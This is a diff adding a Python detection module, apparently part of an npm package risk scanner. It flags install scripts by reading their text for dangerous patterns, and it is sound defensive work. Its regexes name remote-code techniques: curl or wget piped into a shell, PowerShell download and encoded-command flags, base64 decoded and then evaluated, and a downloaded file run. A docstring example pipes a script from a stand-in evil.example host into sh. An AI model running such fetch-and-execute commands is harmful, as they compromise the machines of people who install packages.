@@ -1,0 +1,160 @@
+# install_scripts.py: signals about the scripts npm runs by itself when a package is installed (category "behaviour").
+# Signs up with the checkpoint in registry.py. Needs no network and NEVER runs anything: it only reads the script TEXT.
+#
+# Why: install scripts are the most common way a bad package runs code on your machine the moment you install it.
+# But a plain install script is normal ("node-gyp rebuild", "node install.js"), so only DANGEROUS patterns raise points.
+# A flag is a risk estimate, not proof: we cannot know what a script really does without running it.
+#
+# LIMITS (on purpose): a script that only says "node setup.js" is not flagged, even if setup.js is bad; looking inside
+# the package files is Step 6 (optional). Hidden or unusual spellings can slip past a pattern list.
+import re
+from collections.abc import Callable
+from dataclasses import dataclass
+
+from app import config
+from app.models import PackageMetadata, SignalFlag
+from app.signals.registry import register_signal
+
+# SPEED: a package author controls this text, so every check below must be fast on hostile input (thousands of repeated
+# "curl"). That is why most checks are small Python steps (split into commands, look for A then B) and not one big
+# regular expression that rescans the text for each repeat. The test "a hostile script cannot make the checks slow" guards it.
+
+DOWNLOADER = re.compile(r"\b(?:curl|wget)\b", re.IGNORECASE)
+RUNNER_START = re.compile(r"\s*(?:sudo\s+)?(?:\S*/)?(?:sh|bash|zsh|dash|ksh|node|nodejs|python[0-9.]*|perl|ruby)\b", re.IGNORECASE)
+RUN_FILE_START = re.compile(r"\s*(?:\./\S|(?:sh|bash|zsh|node|nodejs|python[0-9.]*|perl|ruby)\s+\S)", re.IGNORECASE)
+MAKE_EXECUTABLE = re.compile(r"\bchmod\s+(?:[ugoa]*\+[rw]*x|[0-7]{3,4})\b", re.IGNORECASE)
+SHELL_ON_DOWNLOAD = re.compile(r"\b(?:sh|bash|zsh)\s+-c\s+[\"']?(?:\$\(|`)\s*(?:curl|wget)\b", re.IGNORECASE)
+NODE_WITH_CODE_FLAG = re.compile(r"\bnode(?:js)?\b[^;&|]{0,500}?\s(?:-e|-p|--eval|--print)\b", re.IGNORECASE)
+WEB_ADDRESS = re.compile(r"https?://", re.IGNORECASE)
+POWERSHELL = re.compile(r"\b(?:powershell|pwsh)(?:\.exe)?\b", re.IGNORECASE)
+POWERSHELL_DANGER = re.compile(
+    r"(?:\s-e(?:nc|ncodedcommand)?\b|\biex\b|invoke-expression|downloadstring|downloadfile|invoke-webrequest|\biwr\b|start-bitstransfer|-w(?:indowstyle)?\s+hidden)",
+    re.IGNORECASE,
+)
+BASE64_DECODE = re.compile(r"(?:base64\s+(?:-d\b|-D\b|--decode)|buffer\.from\([^)]{0,200}['\"]base64['\"]|\batob\s*\(|frombase64string)", re.IGNORECASE)
+RUNS_TEXT = re.compile(r"(?:\beval\b|new\s+function\s*\(|\|\s*(?:sh|bash|zsh|node)\b)", re.IGNORECASE)
+EVAL_CALL = re.compile(r"(?:\beval\s*\(|\bnew\s+function\s*\()", re.IGNORECASE)
+COMMAND_SEPARATORS = re.compile(r";|&&|\|\|")  # what ends one command and starts the next
+
+
+def commands_of(script_text: str, newline_means: str) -> list[str]:
+    """Split a script into commands. A new line separates commands (newline_means=";") or just continues one (" ")."""
+    return COMMAND_SEPARATORS.split(re.sub(r"[\r\n]+", newline_means, script_text))
+
+
+def pipes_download_into_runner(text: str) -> bool:
+    """curl or wget, then (later in the same pipeline) a shell, node or python reading it: `curl x | sh`."""
+    for command in commands_of(text, " "):
+        seen_download = False
+        for stage in command.split("|"):
+            if seen_download and RUNNER_START.match(stage):
+                return True
+            seen_download = seen_download or bool(DOWNLOADER.search(stage))
+    return False
+
+
+def node_code_flag_then_web_address(text: str) -> bool:
+    """`node -e "..."` or `node -p "..."` whose text mentions a web address. A plain `node -e "require('./x')"` is fine."""
+    flag = NODE_WITH_CODE_FLAG.search(text)
+    return bool(flag and WEB_ADDRESS.search(text, flag.end()))
+
+
+def powershell_with_danger(text: str) -> bool:
+    first = POWERSHELL.search(text)
+    return bool(first and POWERSHELL_DANGER.search(text, first.end()))
+
+
+def downloads_then_runs(text: str) -> bool:
+    """A download, and then in a LATER command (or the same one) chmod +x on it or a run of a file: `curl -o x u && ./x`."""
+    seen_download = False
+    for command in commands_of(text, ";"):
+        if seen_download and (RUN_FILE_START.match(command) or MAKE_EXECUTABLE.search(command)):
+            return True
+        seen_download = seen_download or bool(DOWNLOADER.search(command))
+    return False
+
+
+def decodes_base64_and_runs(text: str) -> bool:
+    return bool(BASE64_DECODE.search(text) and RUNS_TEXT.search(text))
+
+
+@dataclass(frozen=True)
+class ScriptPattern:
+    """One dangerous thing to look for in a script."""
+
+    name: str                      # shown to the user: "curl or wget piped into a shell"
+    points: float
+    found_in: Callable[[str], bool]
+    hides: tuple[str, ...] = ()    # weaker patterns that are the same thing seen from a smaller angle (not listed twice)
+
+
+def searching(regex: re.Pattern[str]) -> Callable[[str], bool]:
+    return lambda text: bool(regex.search(text))
+
+
+PATTERNS = [
+    ScriptPattern("curl or wget piped into a shell or interpreter", config.SCRIPT_POINTS_REMOTE_CODE, pipes_download_into_runner),
+    ScriptPattern("a shell run on the text curl or wget downloaded", config.SCRIPT_POINTS_REMOTE_CODE, searching(SHELL_ON_DOWNLOAD)),
+    ScriptPattern("node -e or -p running code that mentions a web address", config.SCRIPT_POINTS_REMOTE_CODE, node_code_flag_then_web_address),
+    ScriptPattern("powershell with an encoded, downloading or hidden command", config.SCRIPT_POINTS_REMOTE_CODE, powershell_with_danger, hides=("powershell",)),
+    ScriptPattern("downloads a file and then runs it or makes it executable", config.SCRIPT_POINTS_DOWNLOAD_AND_RUN, downloads_then_runs),
+    ScriptPattern("decodes base64 and runs the result", config.SCRIPT_POINTS_BASE64_AND_RUN, decodes_base64_and_runs, hides=("eval or new Function", "decodes base64")),
+    ScriptPattern("eval or new Function", config.SCRIPT_POINTS_EVAL, searching(EVAL_CALL)),
+    ScriptPattern("decodes base64", config.SCRIPT_POINTS_BASE64, searching(BASE64_DECODE)),
+    ScriptPattern("powershell", config.SCRIPT_POINTS_POWERSHELL, searching(POWERSHELL)),
+]
+
+
+def matching_patterns(script_text: str) -> list[ScriptPattern]:
+    """The dangerous patterns found in one script, without the ones a stronger pattern already covers.
+
+    Example: matching_patterns("curl http://x | sh") -> [<curl or wget piped into a shell or interpreter>]
+             matching_patterns("node-gyp rebuild")   -> []
+    """
+    found = [item for item in PATTERNS if item.found_in(script_text)]
+    hidden = {name for item in found for name in item.hides}
+    return [item for item in found if item.name not in hidden]
+
+
+def printable(text: str) -> str:
+    """The script text made safe to show: control characters (new lines, escape codes) become spaces and it is cut short.
+    It is still untrusted TEXT: the screen must show it as plain text, never as HTML."""
+    cleaned = re.sub(r"[\x00-\x1f\x7f]", " ", text)
+    if len(cleaned) > config.SCRIPT_REASON_MAX_CHARS:
+        return cleaned[: config.SCRIPT_REASON_MAX_CHARS] + "..."
+    return cleaned
+
+
+@register_signal("install_script_dangerous", category="behaviour")
+def dangerous_install_script(metadata: PackageMetadata) -> list[SignalFlag]:
+    """Flag a package whose preinstall, install or postinstall script contains a dangerous pattern.
+
+    One flag per package: its points are those of the worst pattern, and its reason shows the exact script line(s).
+    Example: postinstall "curl http://evil.example/x.sh | sh" -> [SignalFlag("install_script_dangerous", 0.9, ...)]
+    """
+    notes: list[str] = []
+    worst = 0.0
+    for script_name, text in metadata.install_scripts.items():
+        if not isinstance(text, str):
+            continue
+        matches = matching_patterns(text)
+        if not matches:
+            continue
+        worst = max(worst, *(item.points for item in matches))
+        notes.append(f'{script_name} runs "{printable(text)}" ({"; ".join(item.name for item in matches)})')
+    if not notes:
+        return []
+    shown = "; ".join(notes[: config.SCRIPT_REASON_MAX_SCRIPTS])
+    return [SignalFlag("install_script_dangerous", worst, f"Install script looks dangerous: {shown}. npm runs it on its own when the package is installed.")]
+
+
+@register_signal("install_script_too_long", category="behaviour")
+def very_long_install_script(metadata: PackageMetadata) -> list[SignalFlag]:
+    """Flag an install script longer than we keep: the rest was never checked, and padding can hide a payload."""
+    if not metadata.install_scripts_truncated:
+        return []
+    return [SignalFlag(
+        "install_script_too_long", config.SCRIPT_POINTS_TRUNCATED,
+        f"An install script is longer than {config.MAX_SCRIPT_TEXT_LENGTH:,} characters, so only its start was checked. "
+        "A very long install script can hide what it really does.",
+    )]
